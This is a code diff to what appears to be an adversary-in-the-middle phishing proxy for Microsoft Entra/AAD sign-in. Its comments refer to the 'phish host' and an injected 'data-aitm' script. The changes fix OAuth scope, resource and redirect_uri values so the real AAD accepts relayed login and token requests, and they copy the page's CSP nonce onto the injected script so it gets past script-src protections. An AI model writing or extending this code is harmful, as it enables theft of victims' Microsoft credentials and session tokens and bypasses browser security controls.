@@ -172,6 +172,11 @@ function mapHostTokens(str, map) {
     }
     if (!host || !host.includes('.')) return token;
     if (/^\d+(?:\.\d+)+$/.test(host)) return token; // version strings / IPs
+    // `https://<host>/.default` is an AAD *identifier URI* (a resource), resolved
+    // by exact string, not by DNS. MSAL sends it as the scope. Rewriting it to our
+    // host yields `AADSTS500011: resource principal ... was not found`, so keep
+    // the real host (and no proxy port) for a `/.default` scope.
+    if (/^\/\.default\b/i.test(whole.slice(offset + token.length))) return prefix + host;
     const mapped = mapHost(host, map);
     if (!mapped) return token;
     // Already has an explicit port after it? Leave it alone.
@@ -218,6 +223,28 @@ function splitUrl(value) {
 // resolve them by exact string, so rewriting yields
 // `AADSTS500011` (scope) or `AADSTS50011` (redirect_uri).
 const KEEP_HOSTS = new Set(['scope', 'resource', 'redirect_uri', 'post_logout_redirect_uri']);
+
+// `scope=` / `resource=` are AAD identifier URIs (resources): AAD resolves them by
+// exact string, not by DNS. The page builds them on the phish host
+// (`https://outlook.<base>:8443/.default`), which AAD does not know, giving
+// `AADSTS500011: resource principal ... was not found`. Unmap our hosts back to
+// the real origin (and drop our port) so AAD resolves the resource.
+function unmapScopeValue(value, map) {
+  if (typeof value !== 'string' || !value || !map.entries.length) return value;
+  let dec;
+  try {
+    dec = decodeURIComponent(value.replace(/\+/g, ' '));
+  } catch (err) {
+    dec = value;
+  }
+  const port = map.port && Number(map.port) !== 443 ? `:${map.port}` : '';
+  for (const e of map.entries) {
+    const re = new RegExp(escapeRegExp(e.phish) + (port ? `(?:${escapeRegExp(port)})?` : ''), 'gi');
+    dec = dec.replace(re, e.orig);
+  }
+  return encodeURIComponent(dec);
+}
+
 function rewriteQueryAndFragment(rest, map) {
   const q = rest.indexOf('?');
   if (q === -1) return replaceEmbeddedHosts(rest, map);
@@ -226,10 +253,51 @@ function rewriteQueryAndFragment(rest, map) {
   const kept = query.split('&').map((kv) => {
     const eq = kv.indexOf('=');
     const key = (eq === -1 ? kv : kv.slice(0, eq)).toLowerCase();
-    if (KEEP_HOSTS.has(key)) return kv;
+    if (KEEP_HOSTS.has(key)) {
+      if ((key === 'scope' || key === 'resource') && eq !== -1) {
+        return kv.slice(0, eq + 1) + unmapScopeValue(kv.slice(eq + 1), map);
+      }
+      return kv;
+    }
     return replaceEmbeddedHosts(kv, map);
   });
   return replaceEmbeddedHosts(path, map) + '?' + kept.join('&');
+}
+
+// The same identifier-URI fix, but for an *inbound request* query. A page builds
+// MSAL's `/authorize?...&scope=https://outlook.<base>:8443/.default` and the
+// proxy forwards the path verbatim, so AAD sees our host. Unmap scope/resource
+// on the way upstream.
+function rewriteRequestQuery(pathWithQuery, map) {
+  const q = pathWithQuery.indexOf('?');
+  if (q === -1) return pathWithQuery;
+  const path = pathWithQuery.slice(0, q);
+  const query = pathWithQuery.slice(q + 1);
+  const parts = query.split('&').map((kv) => {
+    const eq = kv.indexOf('=');
+    const key = (eq === -1 ? kv : kv.slice(0, eq)).toLowerCase();
+    if ((key === 'scope' || key === 'resource' || key === 'redirect_uri') && eq !== -1) {
+      return kv.slice(0, eq + 1) + unmapScopeValue(kv.slice(eq + 1), map);
+    }
+    return kv;
+  });
+  return `${path}?${parts.join('&')}`;
+}
+
+// Same fix for an x-www-form-urlencoded request body: MSAL's token exchange
+// POSTs `redirect_uri=`/`scope=`, which must match what /authorize sent upstream
+// (unmapped) or AAD answers 400.
+function rewriteFormBody(bodyText, map) {
+  if (!map || !map.entries || !map.entries.length || typeof bodyText !== 'string' || !bodyText) return bodyText;
+  const ct = null;
+  return bodyText.split('&').map((kv) => {
+    const eq = kv.indexOf('=');
+    const key = (eq === -1 ? kv : kv.slice(0, eq)).toLowerCase();
+    if ((key === 'scope' || key === 'resource' || key === 'redirect_uri') && eq !== -1) {
+      return kv.slice(0, eq + 1) + unmapScopeValue(kv.slice(eq + 1), map);
+    }
+    return kv;
+  }).join('&');
 }
 
 function rewriteUrl(value, map, baseHref) {
@@ -352,6 +420,10 @@ class HtmlRewriter {
     this.baseHref = options.baseHref || null;
     this.injectJs = options.injectJs || '';
     this.injectCss = options.injectCss || '';
+    // A page whose CSP has `script-src 'nonce-…'` blocks an injected inline
+    // <script> unless it carries the same nonce. The relay takes it from the
+    // response CSP header and passes it here.
+    this.injectNonce = options.injectNonce || '';
     this.sink = options.sink || (() => {});
     this.stack = [];
     this.rawtext = null;
@@ -541,7 +613,8 @@ class HtmlRewriter {
   maybeInjectJs() {
     if (this.injectedJs || !this.injectJs) return;
     this.injectedJs = true;
-    this.write(`<script data-aitm="1">${this.injectJs}</script>`);
+    const nonce = this.injectNonce ? ` nonce="${this.injectNonce}"` : '';
+    this.write(`<script data-aitm="1"${nonce}>${this.injectJs}</script>`);
   }
 
   injectJsEligible(value) {
@@ -684,6 +757,9 @@ module.exports = {
   buildHostMap,
   buildTextReplacer,
   mapHost,
+  rewriteRequestQuery,
+  rewriteFormBody,
+  unmapScopeValue,
   escapeText,
   escapeAttr,
   VOID,
